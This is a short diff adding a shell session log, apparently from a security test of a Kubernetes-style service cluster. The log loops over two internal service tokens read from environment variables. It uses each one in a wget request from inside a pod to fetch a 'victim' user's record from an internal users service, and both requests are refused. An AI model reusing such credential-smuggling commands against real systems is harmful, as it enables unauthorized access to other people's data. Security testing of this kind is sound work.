@@ -1,0 +1,6 @@
+$ for v in TOKEN_DESDE_ORQUESTADOR TOKEN_HACIA_PAGOS; do printf '%-24s ' $v; echo "$(kx motor sh -c "wget -T 5 -qO- --header \"X-Internal-Service-Token: \$$v\" http://usuarios:8001/internal/users/$VICTIMA 2>&1")"; done
+TOKEN_DESDE_ORQUESTADOR  command terminated with exit code 1
+wget: can't connect to remote host (10.43.14.58): Connection refused
+TOKEN_HACIA_PAGOS        command terminated with exit code 1
+wget: can't connect to remote host (10.43.14.58): Connection refused
+
